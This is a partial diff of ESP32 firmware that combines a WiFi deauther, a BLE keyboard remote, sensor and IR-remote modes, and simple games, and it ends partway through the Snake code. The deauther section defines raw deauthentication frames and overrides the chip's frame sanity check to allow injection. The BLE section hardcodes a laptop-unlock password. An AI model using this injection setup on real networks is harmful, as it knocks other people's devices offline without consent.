@@ -1,0 +1,2769 @@
+/*
+  ESP32 Deauther + BLE Keyboard Remote + MPU6050 Motion Sensor + IR Remote + Games
+  All I2C devices on same bus: SDA=4, SCL=5
+  Buttons: NEXT=33, SELECT=32, BACK=25, LEFT=34, RIGHT=36
+  
+  WARNING: Deauther functionality is for educational purposes only!
+  Use only on your own networks with permission.
+*/
+
+#include <Wire.h>
+#include <Adafruit_SSD1306.h>
+#include <Adafruit_MPU6050.h>
+#include <Adafruit_Sensor.h>
+#include <WiFi.h>
+#include <esp_wifi.h>
+#include <WebServer.h>
+#include <BleKeyboard.h>
+#include <IRremoteESP8266.h>
+#include <IRsend.h>
+#include <IRrecv.h>
+#include <IRutils.h>
+
+/* ==================== DISPLAY SETTINGS ==================== */
+#define SCREEN_WIDTH 128
+#define SCREEN_HEIGHT 64
+#define OLED_ADDR 0x3C
+#define OLED_SDA 4
+#define OLED_SCL 5
+#define OLED_RESET -1
+
+Adafruit_SSD1306 display(SCREEN_WIDTH, SCREEN_HEIGHT, &Wire, OLED_RESET);
+
+/* ==================== MPU6050 SETTINGS ==================== */
+#define MPU_ADDR_1 0x68
+#define MPU_ADDR_2 0x69
+Adafruit_MPU6050 mpu;
+bool mpuPresent = false;
+
+float ax = 0, ay = 0, az = 0;
+float gx = 0, gy = 0, gz = 0;
+float temperature = 0;
+unsigned long lastMPURead = 0;
+
+/* ==================== IR REMOTE SETTINGS ==================== */
+#define IR_SEND_PIN 26
+#define IR_RECV_PIN 35
+#define MAX_CODES 10
+
+IRsend irsend(IR_SEND_PIN);
+IRrecv irrecv(IR_RECV_PIN);
+decode_results results;
+
+uint32_t irCodes[MAX_CODES];
+int irCodeCount = 0;
+
+enum IRState { IR_IDLE, IR_LEARN, IR_SEND_STORED, IR_BLAST } irState = IR_IDLE;
+int irSendIndex = 0;
+bool irBlastActive = false;
+int irBlastCount = 0;
+unsigned long irLearnStart = 0;
+
+/* ==================== BUTTONS ==================== */
+#define BTN_NEXT   33
+#define BTN_SELECT 32
+#define BTN_BACK   25
+#define BTN_LEFT   34
+#define BTN_RIGHT  36
+
+const int buttonPins[5] = {BTN_NEXT, BTN_SELECT, BTN_BACK, BTN_LEFT, BTN_RIGHT};
+const char* buttonNames[5] = {"NEXT", "SELECT", "BACK", "LEFT", "RIGHT"};
+
+unsigned long lastPress[5] = {0, 0, 0, 0, 0};
+unsigned long pressStart[5] = {0, 0, 0, 0, 0};
+unsigned long lastDebounceTime[5] = {0, 0, 0, 0, 0};
+bool longPressTriggered[5] = {false, false, false, false, false};
+int lastButtonState[5] = {HIGH, HIGH, HIGH, HIGH, HIGH};
+const unsigned long debounceDelay = 50;
+
+/* ==================== BLE KEYBOARD ==================== */
+BleKeyboard bleKeyboard("ESP32 Remote Pro", "ESP32", 100);
+
+/* ==================== DEAUTH SETTINGS ==================== */
+#define AP_SSID "ESP32-Deauther"
+#define AP_PASS "esp32wroom32"
+#define NUM_FRAMES_PER_DEAUTH 16
+#define CHANNEL_MAX 13
+#define DEAUTH_TYPE_SINGLE 0
+#define DEAUTH_TYPE_ALL 1
+#define MAX_NETWORKS 20
+
+typedef struct {
+  uint8_t frame_control[2];
+  uint8_t duration[2];
+  uint8_t station[6];
+  uint8_t sender[6];
+  uint8_t access_point[6];
+  uint8_t fragment_sequence[2];
+  uint16_t reason;
+} __attribute__((packed)) deauth_frame_t;
+
+typedef struct {
+  uint16_t frame_ctrl;
+  uint16_t duration;
+  uint8_t dest[6];
+  uint8_t src[6];
+  uint8_t bssid[6];
+  uint16_t sequence_ctrl;
+} __attribute__((packed)) mac_hdr_t;
+
+const wifi_promiscuous_filter_t filt = {
+  .filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA
+};
+
+/* ==================== GLOBAL VARIABLES ==================== */
+enum Mode { 
+  MODE_SELECTOR, 
+  MODE_DEAUTHER, 
+  MODE_BLE_REMOTE, 
+  MODE_MPU6050, 
+  MODE_IR_REMOTE,
+  MODE_GAMES
+};
+Mode currentMode = MODE_SELECTOR;
+
+enum ScreenID {
+  SCR_MODE_SELECT,
+  SCR_DEAUTH_MAIN,
+  SCR_DEAUTH_WIFI,
+  SCR_DEAUTH_WIFI_SCAN,
+  SCR_DEAUTH_WIFI_LIST,
+  SCR_DEAUTH_ATTACK,
+  SCR_DEAUTH_ALL,
+  SCR_DEAUTH_STATUS,
+  SCR_DEAUTH_SETTINGS,
+  SCR_BLE_MAIN,
+  SCR_BLE_MEDIA,
+  SCR_BLE_APPS,
+  SCR_BLE_SYSTEM,
+  SCR_BLE_UNLOCK,
+  SCR_BLE_CAMERA,
+  SCR_MPU_MAIN,
+  SCR_MPU_ACCEL,
+  SCR_MPU_GYRO,
+  SCR_MPU_TEMP,
+  SCR_MPU_CALIBRATE,
+  SCR_IR_MAIN
+};
+
+ScreenID currentScreen = SCR_MODE_SELECT;
+ScreenID lastScreen = SCR_MODE_SELECT;
+int cursor = 0;
+int scrollTop = 0;
+#define VISIBLE_ITEMS 5
+
+const char* modeItems[] = {
+  "Deauther Mode", 
+  "BLE Remote Mode", 
+  "MPU6050 Sensor", 
+  "IR Remote",
+  "Games"
+};
+const int modeCount = 5;
+
+/* ==================== DEAUTHER VARIABLES ==================== */
+String wifiSSID[MAX_NETWORKS];
+String wifiBSSID[MAX_NETWORKS];
+int wifiChannels[MAX_NETWORKS];
+int wifiRSSI[MAX_NETWORKS];
+int wifiCount = 0;
+int selectedNetwork = 0;
+
+deauth_frame_t deauth_frame;
+int deauth_type = DEAUTH_TYPE_SINGLE;
+int eliminated_stations = 0;
+int curr_channel = 1;
+bool deauth_active = false;
+bool isScanning = false;
+
+WebServer server(80);
+
+/* ==================== BLE REMOTE VARIABLES ==================== */
+enum BLEScreen {
+  BLE_MAIN,
+  BLE_MEDIA,
+  BLE_APPS,
+  BLE_SYSTEM,
+  BLE_UNLOCK,
+  BLE_CAMERA
+};
+BLEScreen bleScreen = BLE_MAIN;
+int bleSelection = 0;
+
+const char* bleMainItems[] = { "Media", "Applications", "System", "Unlock Laptop", "Camera" };
+const int bleMainCount = 5;
+
+const char* bleMediaItems[] = { "Play/Pause", "Next Track", "Prev Track", "Vol Up", "Vol Down", "Mute", "Stop" };
+const int bleMediaCount = 7;
+
+const char* bleAppItems[] = { "Chrome", "Brave", "Media Player", "Switch Window", "Exit App" };
+const int bleAppCount = 5;
+
+const char* bleSystemItems[] = { "Lock PC", "Sleep", "Shutdown", "Vol Up", "Vol Down", "Mute" };
+const int bleSystemCount = 6;
+
+const char* bleCameraItems[] = { "Windows Camera", "OBS", "Capture Photo", "Start/Stop Video" };
+const int bleCameraCount = 4;
+
+const char* bleUnlockItems[] = { "Send Password (7067)", "Change Password" };
+const int bleUnlockCount = 2;
+
+const char* unlockPassword = "7067";
+
+/* ==================== MPU6050 VARIABLES ==================== */
+enum MPUScreen {
+  MPU_MAIN,
+  MPU_ACCEL,
+  MPU_GYRO,
+  MPU_TEMP,
+  MPU_CALIBRATE
+};
+MPUScreen mpuScreen = MPU_MAIN;
+int mpuSelection = 0;
+
+const char* mpuMainItems[] = { "Accelerometer", "Gyroscope", "Temperature", "Calibrate", "< Back" };
+const int mpuMainCount = 5;
+
+float accelOffsetX = 0, accelOffsetY = 0, accelOffsetZ = 0;
+float gyroOffsetX = 0, gyroOffsetY = 0, gyroOffsetZ = 0;
+bool mpuCalibrated = false;
+
+/* ==================== IR REMOTE VARIABLES ==================== */
+int irMenuIndex = 0;
+const char* irMenuItems[] = { "Learn IR", "Send Stored", "Random Send", "Blast", "Clear Codes" };
+const int irMenuCount = 5;
+
+/* ==================== GAME VARIABLES ==================== */
+enum GameScreen {
+  GAME_SELECT,
+  GAME_SNAKE,
+  GAME_PONG,
+  GAME_TETRIS,
+  GAME_FLAPPY,
+  GAME_MAZE
+};
+
+GameScreen currentGame = GAME_SELECT;
+int gameSelection = 0;
+bool gameActive = false;
+bool gamePaused = false;
+unsigned long gameLastUpdate = 0;
+const int gameUpdateDelay = 150;
+
+const char* gameItems[] = {
+  "Snake",
+  "Pong", 
+  "Tetris",
+  "Flappy Bird",
+  "Maze Runner",
+  "< Back"
+};
+const int gameCount = 6;
+
+/* ==================== SNAKE GAME ==================== */
+#define SNAKE_MAX_LENGTH 50
+#define SNAKE_GRID_WIDTH 16
+#define SNAKE_GRID_HEIGHT 8
+
+struct Point {
+  int x;
+  int y;
+};
+
+Point snake[SNAKE_MAX_LENGTH];
+int snakeLength = 3;
+Point snakeFood;
+int snakeDirection = 0;
+bool snakeGameOver = false;
+bool snakeWon = false;
+
+/* ==================== PONG GAME ==================== */
+int paddle1Y = 25;
+int paddle2Y = 25;
+int ballX = 64;
+int ballY = 32;
+int ballSpeedX = 2;
+int ballSpeedY = 2;
+int player1Score = 0;
+int player2Score = 0;
+bool pongActive = true;
+
+/* ==================== TETRIS GAME ==================== */
+#define TETRIS_WIDTH 10
+#define TETRIS_HEIGHT 20
+#define TETRIS_DISPLAY_HEIGHT 8
+
+bool tetrisGrid[TETRIS_WIDTH][TETRIS_HEIGHT];
+int tetrisPiece[4][4];
+int tetrisPieceX = 3;
+int tetrisPieceY = 0;
+int tetrisScore = 0;
+bool tetrisGameOver = false;
+unsigned long tetrisLastFall = 0;
+const int tetrisFallDelay = 500;
+
+const int tetrominos[7][4][4] = {
+  {{0,0,0,0},{1,1,1,1},{0,0,0,0},{0,0,0,0}},
+  {{0,0,0,0},{0,1,1,0},{0,1,1,0},{0,0,0,0}},
+  {{0,0,0,0},{0,1,0,0},{1,1,1,0},{0,0,0,0}},
+  {{0,0,0,0},{0,1,1,0},{1,1,0,0},{0,0,0,0}},
+  {{0,0,0,0},{1,1,0,0},{0,1,1,0},{0,0,0,0}},
+  {{0,0,0,0},{1,0,0,0},{1,1,1,0},{0,0,0,0}},
+  {{0,0,0,0},{0,0,1,0},{1,1,1,0},{0,0,0,0}}
+};
+
+/* ==================== FLAPPY BIRD ==================== */
+int flappyY = 32;
+int flappyVelocity = 0;
+const int gravity = 1;
+const int jumpPower = -8;
+int obstacleX = 128;
+int obstacleGap = 20;
+int obstacleHeight = 20;
+bool flappyGameOver = false;
+int flappyScore = 0;
+
+/* ==================== MAZE GAME ==================== */
+#define MAZE_WIDTH 16
+#define MAZE_HEIGHT 8
+
+typedef struct {
+  int x;
+  int y;
+} Position;
+
+Position mazePlayer;
+Position mazeExit;
+bool mazeGrid[MAZE_WIDTH][MAZE_HEIGHT];
+bool mazeGameOver = false;
+int mazeMoves = 0;
+
+/* ==================== EXTERNAL C FUNCTION ==================== */
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
+  return 0;
+}
+
+/* ==================== FUNCTION PROTOTYPES ==================== */
+void showPopup(const char* message, int duration = 1000);
+void showMessage(String l1, String l2 = "", String l3 = "");
+void showActionFeedback(const char* action);
+void handleButtons();
+void handleButtonPress(int pin);
+void navigateNext();
+void navigateBack();
+void selectCurrent();
+void displayMenu();
+void displayModeSelector();
+
+// Deauther functions
+void initDeauthMode();
+void scanNetworks();
+void initDeauthFrame();
+void startDeauth(int network_index, int attack_type, uint16_t reason);
+void stopDeauth();
+void handleDeauthSelect();
+void displayDeauthScreen();
+void displayWifiList();
+void displayAttackScreen();
+void displayAttackAllScreen();
+void displayStatusScreen();
+void drawMenu(const char* title, const char* items[], int count);
+
+// BLE functions
+void handleBLESelect();
+void displayBLEScreen();
+void triggerMedia(int selection);
+void triggerApp(int selection);
+void triggerSystem(int selection);
+void triggerCamera(int selection);
+void triggerUnlock();
+void runCommand(const char* cmd);
+
+// MPU functions
+void initMPUMode();
+void readMPU();
+void calibrateMPU();
+void handleMPUSelect();
+void displayMPUScreen();
+
+// IR functions
+void initIRMode();
+void handleIRSelect();
+void displayIRScreen();
+void startLearnIR();
+void processLearnIR();
+void startSendStored();
+void processSendStored();
+void sendRandomIR();
+void startBlastIR();
+void processBlastIR();
+
+// Game functions
+void displayGameScreen();
+void handleGameButton(int pin);
+void showGameControls();
+
+// Snake functions
+void initSnakeGame();
+void spawnSnakeFood();
+void updateSnake();
+void drawSnakeGame();
+void handleSnakeControls(int pin);
+
+// Pong functions
+void initPong();
+void updatePong();
+void drawPong();
+void handlePongControls(int pin);
+
+// Tetris functions
+void initTetris();
+void spawnTetrisPiece();
+bool checkTetrisCollision();
+void mergeTetrisPiece();
+void clearTetrisLines();
+void rotateTetrisPiece();
+void updateTetris();
+void drawTetris();
+void handleTetrisControls(int pin);
+
+// Flappy Bird functions
+void initFlappy();
+void updateFlappy();
+void drawFlappy();
+void handleFlappyControls(int pin);
+
+// Maze functions
+void initMaze();
+void drawMaze();
+void handleMazeControls(int pin);
+
+/* ==================== UTILITY FUNCTIONS ==================== */
+void showPopup(const char* message, int duration) {
+  display.clearDisplay();
+  display.setCursor(10, 30);
+  display.print(message);
+  display.display();
+  delay(duration);
+}
+
+void showMessage(String l1, String l2, String l3) {
+  display.clearDisplay();
+  display.setTextSize(1); 
+  display.setTextColor(SSD1306_WHITE); 
+  display.setCursor(0,0);
+  display.println(l1); 
+  if(l2 != "") display.println(l2); 
+  if(l3 != "") display.println(l3); 
+  display.display();
+}
+
+void showActionFeedback(const char* action) {
+  display.clearDisplay();
+  display.setCursor(20, 25);
+  display.println(action);
+  display.setCursor(30, 40);
+  display.println("Sent!");
+  display.display();
+  delay(500);
+  displayMenu();
+}
+
+void showGameControls() {
+  display.clearDisplay();
+  display.setCursor(0, 0);
+  display.println("Game Controls:");
+  display.println("LEFT/RIGHT: Move");
+  display.println("NEXT/SELECT: Action");
+  display.println("BACK: Menu/Pause");
+  display.println("LONG BACK: Exit");
+  display.display();
+  delay(2000);
+}
+
+/* ==================== BUTTON HANDLER ==================== */
+void handleButtons() {
+  for(int i = 0; i < 5; i++) {
+    int pin = buttonPins[i];
+    int reading = digitalRead(pin);
+    
+    if (reading != lastButtonState[i]) {
+      lastDebounceTime[i] = millis();
+    }
+    
+    if ((millis() - lastDebounceTime[i]) > debounceDelay) {
+      if(reading == LOW) {
+        if(pressStart[i] == 0) {
+          pressStart[i] = millis();
+          longPressTriggered[i] = false;
+        }
+        else if(millis() - pressStart[i] > 1000 && !longPressTriggered[i]) {
+          longPressTriggered[i] = true;
+          if(pin == BTN_BACK) {
+            currentMode = MODE_SELECTOR;
+            currentScreen = SCR_MODE_SELECT;
+            cursor = 0;
+            mpuScreen = MPU_MAIN;
+            bleScreen = BLE_MAIN;
+            currentGame = GAME_SELECT;
+            gameActive = false;
+            irState = IR_IDLE;
+            displayMenu();
+          }
+          else if(pin == BTN_LEFT || pin == BTN_RIGHT) {
+            if(currentMode == MODE_GAMES && gameActive) {
+              gamePaused = !gamePaused;
+              showPopup(gamePaused ? "Paused" : "Resumed", 300);
+            }
+          }
+        }
+      }
+      else if(reading == HIGH && pressStart[i] > 0) {
+        if(!longPressTriggered[i]) {
+          handleButtonPress(pin);
+        }
+        pressStart[i] = 0;
+      }
+    }
+    
+    lastButtonState[i] = reading;
+  }
+}
+
+void handleButtonPress(int pin) {
+  switch(currentMode) {
+    case MODE_SELECTOR:
+      if(pin == BTN_NEXT) navigateNext();
+      else if(pin == BTN_SELECT) selectCurrent();
+      else if(pin == BTN_BACK) navigateBack();
+      else if(pin == BTN_RIGHT) selectCurrent();
+      else if(pin == BTN_LEFT) navigateBack();
+      break;
+      
+    case MODE_DEAUTHER:
+    case MODE_BLE_REMOTE:
+    case MODE_MPU6050:
+    case MODE_IR_REMOTE:
+      if(pin == BTN_NEXT) navigateNext();
+      else if(pin == BTN_SELECT) selectCurrent();
+      else if(pin == BTN_BACK) navigateBack();
+      else if(pin == BTN_RIGHT) selectCurrent();
+      else if(pin == BTN_LEFT) navigateBack();
+      break;
+      
+    case MODE_GAMES:
+      handleGameButton(pin);
+      break;
+  }
+}
+
+/* ==================== NAVIGATION ==================== */
+void navigateNext() {
+  switch(currentMode) {
+    case MODE_SELECTOR:
+      cursor = (cursor + 1) % modeCount;
+      break;
+      
+    case MODE_DEAUTHER:
+      switch(currentScreen) {
+        case SCR_MODE_SELECT: break;
+        case SCR_DEAUTH_MAIN: cursor = (cursor + 1) % 3; break;
+        case SCR_DEAUTH_WIFI: cursor = (cursor + 1) % 5; break;
+        case SCR_DEAUTH_WIFI_LIST:
+          if(wifiCount > 0) selectedNetwork = (selectedNetwork + 1) % wifiCount;
+          break;
+        case SCR_DEAUTH_ATTACK: cursor = (cursor + 1) % 3; break;
+        case SCR_DEAUTH_ALL: cursor = (cursor + 1) % 2; break;
+        case SCR_DEAUTH_SETTINGS: cursor = (cursor + 1) % 4; break;
+        default: break;
+      }
+      break;
+      
+    case MODE_BLE_REMOTE:
+      switch(bleScreen) {
+        case BLE_MAIN: bleSelection = (bleSelection + 1) % bleMainCount; break;
+        case BLE_MEDIA: bleSelection = (bleSelection + 1) % bleMediaCount; break;
+        case BLE_APPS: bleSelection = (bleSelection + 1) % bleAppCount; break;
+        case BLE_SYSTEM: bleSelection = (bleSelection + 1) % bleSystemCount; break;
+        case BLE_CAMERA: bleSelection = (bleSelection + 1) % bleCameraCount; break;
+        case BLE_UNLOCK: bleSelection = (bleSelection + 1) % bleUnlockCount; break;
+        default: break;
+      }
+      break;
+      
+    case MODE_MPU6050:
+      switch(mpuScreen) {
+        case MPU_MAIN: 
+          mpuSelection = (mpuSelection + 1) % mpuMainCount; 
+          break;
+        case MPU_CALIBRATE:
+          break;
+        default:
+          break;
+      }
+      break;
+      
+    case MODE_IR_REMOTE:
+      if(irState == IR_IDLE) {
+        irMenuIndex = (irMenuIndex + 1) % irMenuCount;
+      } else if(irState == IR_SEND_STORED) {
+        irSendIndex = (irSendIndex + 1) % irCodeCount;
+      }
+      break;
+      
+    case MODE_GAMES:
+      if(currentGame == GAME_SELECT) {
+        gameSelection = (gameSelection + 1) % gameCount;
+      }
+      break;
+  }
+  displayMenu();
+}
+
+void navigateBack() {
+  switch(currentMode) {
+    case MODE_SELECTOR:
+      break;
+      
+    case MODE_DEAUTHER:
+      if(currentScreen == SCR_DEAUTH_MAIN) {
+        currentMode = MODE_SELECTOR;
+        currentScreen = SCR_MODE_SELECT;
+      } else if(currentScreen == SCR_DEAUTH_WIFI_LIST || 
+                currentScreen == SCR_DEAUTH_ATTACK ||
+                currentScreen == SCR_DEAUTH_ALL ||
+                currentScreen == SCR_DEAUTH_SETTINGS) {
+        currentScreen = SCR_DEAUTH_MAIN;
+      } else if(currentScreen == SCR_DEAUTH_STATUS) {
+        if(deauth_active) stopDeauth();
+        currentScreen = SCR_DEAUTH_MAIN;
+      } else {
+        currentScreen = SCR_DEAUTH_MAIN;
+      }
+      cursor = 0;
+      break;
+      
+    case MODE_BLE_REMOTE:
+      if(bleScreen == BLE_MAIN) {
+        currentMode = MODE_SELECTOR;
+        currentScreen = SCR_MODE_SELECT;
+      } else {
+        bleScreen = BLE_MAIN;
+        bleSelection = 0;
+      }
+      break;
+      
+    case MODE_MPU6050:
+      if(mpuScreen == MPU_MAIN) {
+        currentMode = MODE_SELECTOR;
+        currentScreen = SCR_MODE_SELECT;
+      } else {
+        mpuScreen = MPU_MAIN;
+        mpuSelection = 0;
+      }
+      break;
+      
+    case MODE_IR_REMOTE:
+      if(irState != IR_IDLE) {
+        irState = IR_IDLE;
+      } else {
+        currentMode = MODE_SELECTOR;
+        currentScreen = SCR_MODE_SELECT;
+      }
+      break;
+      
+    case MODE_GAMES:
+      if(currentGame == GAME_SELECT) {
+        currentMode = MODE_SELECTOR;
+        currentScreen = SCR_MODE_SELECT;
+      } else {
+        currentGame = GAME_SELECT;
+        gameActive = false;
+      }
+      break;
+  }
+  displayMenu();
+}
+
+void selectCurrent() {
+  switch(currentMode) {
+    case MODE_SELECTOR:
+      if(cursor == 0) {
+        currentMode = MODE_DEAUTHER;
+        currentScreen = SCR_DEAUTH_MAIN;
+        initDeauthMode();
+      } else if(cursor == 1) {
+        currentMode = MODE_BLE_REMOTE;
+        bleScreen = BLE_MAIN;
+        bleSelection = 0;
+      } else if(cursor == 2) {
+        currentMode = MODE_MPU6050;
+        mpuScreen = MPU_MAIN;
+        mpuSelection = 0;
+        initMPUMode();
+      } else if(cursor == 3) {
+        currentMode = MODE_IR_REMOTE;
+        initIRMode();
+      } else if(cursor == 4) {
+        currentMode = MODE_GAMES;
+        currentGame = GAME_SELECT;
+        gameActive = false;
+        showGameControls();
+      }
+      break;
+      
+    case MODE_DEAUTHER:
+      handleDeauthSelect();
+      break;
+      
+    case MODE_BLE_REMOTE:
+      handleBLESelect();
+      break;
+      
+    case MODE_MPU6050:
+      handleMPUSelect();
+      break;
+      
+    case MODE_IR_REMOTE:
+      handleIRSelect();
+      break;
+      
+    case MODE_GAMES:
+      if(currentGame == GAME_SELECT) {
+        switch(gameSelection) {
+          case 0: currentGame = GAME_SNAKE; initSnakeGame(); gameActive = true; break;
+          case 1: currentGame = GAME_PONG; initPong(); gameActive = true; break;
+          case 2: currentGame = GAME_TETRIS; initTetris(); gameActive = true; break;
+          case 3: currentGame = GAME_FLAPPY; initFlappy(); gameActive = true; break;
+          case 4: currentGame = GAME_MAZE; initMaze(); gameActive = true; break;
+          case 5: navigateBack(); break;
+        }
+      } else {
+        if(currentGame == GAME_SNAKE && (snakeGameOver || snakeWon)) {
+          initSnakeGame();
+        } else if(currentGame == GAME_PONG && !pongActive) {
+          initPong();
+        } else if(currentGame == GAME_TETRIS && tetrisGameOver) {
+          initTetris();
+        } else if(currentGame == GAME_FLAPPY && flappyGameOver) {
+          initFlappy();
+        } else if(currentGame == GAME_MAZE && mazeGameOver) {
+          initMaze();
+        } else if(currentGame == GAME_FLAPPY && !flappyGameOver) {
+          flappyVelocity = jumpPower;
+        }
+      }
+      break;
+  }
+  displayMenu();
+}
+
+/* ==================== DISPLAY FUNCTIONS ==================== */
+void displayMenu() {
+  display.clearDisplay();
+  display.setTextSize(1);
+  display.setTextColor(SSD1306_WHITE);
+  
+  switch(currentMode) {
+    case MODE_SELECTOR:
+      displayModeSelector();
+      break;
+    case MODE_DEAUTHER:
+      displayDeauthScreen();
+      break;
+    case MODE_BLE_REMOTE:
+      displayBLEScreen();
+      break;
+    case MODE_MPU6050:
+      displayMPUScreen();
+      break;
+    case MODE_IR_REMOTE:
+      displayIRScreen();
+      break;
+    case MODE_GAMES:
+      displayGameScreen();
+      break;
+  }
+  
+  // REMOVED: Mode indicator line at bottom
+  // display.setCursor(0, 55);
+  // display.print("Mode: ");
+  // if(currentMode == MODE_DEAUTHER) display.print("Deauth");
+  // else if(currentMode == MODE_BLE_REMOTE) display.print("BLE");
+  // else if(currentMode == MODE_MPU6050) display.print("MPU");
+  // else if(currentMode == MODE_IR_REMOTE) display.print("IR");
+  // else if(currentMode == MODE_GAMES) display.print("Games");
+  // else display.print("Selector");
+  
+  display.display();
+}
+
+void displayModeSelector() {
+  // REMOVED: "Select Mode:" header and line
+  // display.setCursor(0, 0);
+  // display.println("Select Mode:");
+  // display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  for(int i = 0; i < modeCount; i++) {
+    display.setCursor(0, 2 + i * 10);  // Adjusted Y position to start from top
+    if(i == cursor) {
+      display.print("> ");
+      display.setTextColor(SSD1306_BLACK, SSD1306_WHITE);
+      display.print(modeItems[i]);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.print("  ");
+      display.print(modeItems[i]);
+    }
+  }
+}
+
+/* ==================== GAME DISPLAY FUNCTION ==================== */
+void displayGameScreen() {
+  if(!gameActive) {
+    display.setCursor(0, 0);
+    display.println("Select Game:");
+    display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+    
+    for(int i = 0; i < gameCount; i++) {
+      display.setCursor(0, 20 + i * 8);
+      if(i == gameSelection) {
+        display.print("> ");
+        display.setTextColor(SSD1306_BLACK, SSD1306_WHITE);
+        display.print(gameItems[i]);
+        display.setTextColor(SSD1306_WHITE);
+      } else {
+        display.print("  ");
+        display.print(gameItems[i]);
+      }
+    }
+  } else {
+    if(gamePaused) {
+      display.clearDisplay();
+      display.setCursor(40, 30);
+      display.print("PAUSED");
+      display.setCursor(20, 45);
+      display.print("SEL to resume");
+      display.display();
+      return;
+    }
+    
+    switch(currentGame) {
+      case GAME_SNAKE:
+        if(millis() - gameLastUpdate > gameUpdateDelay) {
+          updateSnake();
+          gameLastUpdate = millis();
+        }
+        drawSnakeGame();
+        break;
+      case GAME_PONG:
+        if(millis() - gameLastUpdate > gameUpdateDelay) {
+          updatePong();
+          gameLastUpdate = millis();
+        }
+        drawPong();
+        break;
+      case GAME_TETRIS:
+        if(millis() - gameLastUpdate > gameUpdateDelay) {
+          updateTetris();
+          gameLastUpdate = millis();
+        }
+        drawTetris();
+        break;
+      case GAME_FLAPPY:
+        if(millis() - gameLastUpdate > gameUpdateDelay) {
+          updateFlappy();
+          gameLastUpdate = millis();
+        }
+        drawFlappy();
+        break;
+      case GAME_MAZE:
+        drawMaze();
+        break;
+      default:
+        break;
+    }
+  }
+}
+
+/* ==================== GAME BUTTON HANDLER ==================== */
+void handleGameButton(int pin) {
+  if(!gameActive) {
+    // In game selection menu
+    if(pin == BTN_NEXT || pin == BTN_RIGHT) {
+      gameSelection = (gameSelection + 1) % gameCount;
+    }
+    else if(pin == BTN_LEFT) {
+      gameSelection = (gameSelection - 1 + gameCount) % gameCount;
+    }
+    else if(pin == BTN_SELECT) {
+      selectCurrent();  // This will launch the selected game
+    }
+    else if(pin == BTN_BACK) {
+      navigateBack();
+    }
+    return;
+  }
+  
+  // In active game
+  if(gamePaused) {
+    if(pin == BTN_SELECT) {
+      gamePaused = false;
+      showPopup("Resumed", 300);
+    }
+    else if(pin == BTN_BACK) {
+      gameActive = false;
+      currentGame = GAME_SELECT;
+    }
+    return;
+  }
+  
+  // Handle game-specific controls
+  switch(currentGame) {
+    case GAME_SNAKE:
+      handleSnakeControls(pin);
+      break;
+    case GAME_PONG:
+      handlePongControls(pin);
+      break;
+    case GAME_TETRIS:
+      handleTetrisControls(pin);
+      break;
+    case GAME_FLAPPY:
+      handleFlappyControls(pin);
+      break;
+    case GAME_MAZE:
+      handleMazeControls(pin);
+      break;
+    default:
+      break;
+  }
+}
+
+/* ==================== SNAKE GAME FUNCTIONS ==================== */
+void initSnakeGame() {
+  snakeLength = 3;
+  snake[0] = {5, 4};
+  snake[1] = {4, 4};
+  snake[2] = {3, 4};
+  snakeDirection = 0;
+  snakeGameOver = false;
+  snakeWon = false;
+  spawnSnakeFood();
+}
+
+void spawnSnakeFood() {
+  bool validPosition;
+  do {
+    validPosition = true;
+    snakeFood.x = random(0, SNAKE_GRID_WIDTH);
+    snakeFood.y = random(0, SNAKE_GRID_HEIGHT);
+    
+    for(int i = 0; i < snakeLength; i++) {
+      if(snake[i].x == snakeFood.x && snake[i].y == snakeFood.y) {
+        validPosition = false;
+        break;
+      }
+    }
+  } while(!validPosition);
+}
+
+void updateSnake() {
+  if(snakeGameOver || snakeWon) return;
+  
+  Point newHead = snake[0];
+  
+  switch(snakeDirection) {
+    case 0: newHead.x++; break;
+    case 1: newHead.y++; break;
+    case 2: newHead.x--; break;
+    case 3: newHead.y--; break;
+  }
+  
+  if(newHead.x < 0 || newHead.x >= SNAKE_GRID_WIDTH || 
+     newHead.y < 0 || newHead.y >= SNAKE_GRID_HEIGHT) {
+    snakeGameOver = true;
+    return;
+  }
+  
+  if(newHead.x == snakeFood.x && newHead.y == snakeFood.y) {
+    if(snakeLength < SNAKE_MAX_LENGTH) {
+      snakeLength++;
+      
+      for(int i = snakeLength - 1; i > 0; i--) {
+        snake[i] = snake[i-1];
+      }
+      snake[0] = newHead;
+      
+      if(snakeLength >= SNAKE_MAX_LENGTH) {
+        snakeWon = true;
+        return;
+      }
+      
+      spawnSnakeFood();
+    }
+  } else {
+    for(int i = snakeLength - 1; i > 0; i--) {
+      snake[i] = snake[i-1];
+    }
+    snake[0] = newHead;
+  }
+  
+  for(int i = 1; i < snakeLength; i++) {
+    if(snake[0].x == snake[i].x && snake[0].y == snake[i].y) {
+      snakeGameOver = true;
+      return;
+    }
+  }
+}
+
+void drawSnakeGame() {
+  display.clearDisplay();
+  
+  display.drawRect(0, 0, 128, 64, SSD1306_WHITE);
+  
+  int cellWidth = 128 / SNAKE_GRID_WIDTH;
+  int cellHeight = 64 / SNAKE_GRID_HEIGHT;
+  
+  for(int i = 0; i < snakeLength; i++) {
+    int x = snake[i].x * cellWidth;
+    int y = snake[i].y * cellHeight;
+    
+    if(i == 0) {
+      display.fillRect(x + 1, y + 1, cellWidth - 2, cellHeight - 2, SSD1306_WHITE);
+    } else {
+      display.drawRect(x + 1, y + 1, cellWidth - 2, cellHeight - 2, SSD1306_WHITE);
+    }
+  }
+  
+  int foodX = snakeFood.x * cellWidth;
+  int foodY = snakeFood.y * cellHeight;
+  display.fillCircle(foodX + cellWidth/2, foodY + cellHeight/2, 3, SSD1306_WHITE);
+  
+  display.setCursor(90, 55);
+  display.print("Score:");
+  display.print(snakeLength - 3);
+  
+  if(snakeGameOver) {
+    display.setCursor(30, 30);
+    display.print("GAME OVER");
+    display.setCursor(20, 45);
+    display.print("SEL to restart");
+  } else if(snakeWon) {
+    display.setCursor(30, 30);
+    display.print("YOU WIN!");
+  }
+  
+  display.display();
+}
+
+void handleSnakeControls(int pin) {
+  if(snakeGameOver || snakeWon) {
+    if(pin == BTN_SELECT) {
+      initSnakeGame();
+    }
+    return;
+  }
+  
+  switch(pin) {
+    case BTN_RIGHT:
+      if(snakeDirection != 2) snakeDirection = 0;
+      break;
+    case BTN_LEFT:
+      if(snakeDirection != 0) snakeDirection = 2;
+      break;
+    case BTN_NEXT:
+      if(snakeDirection != 3) snakeDirection = 1;
+      break;
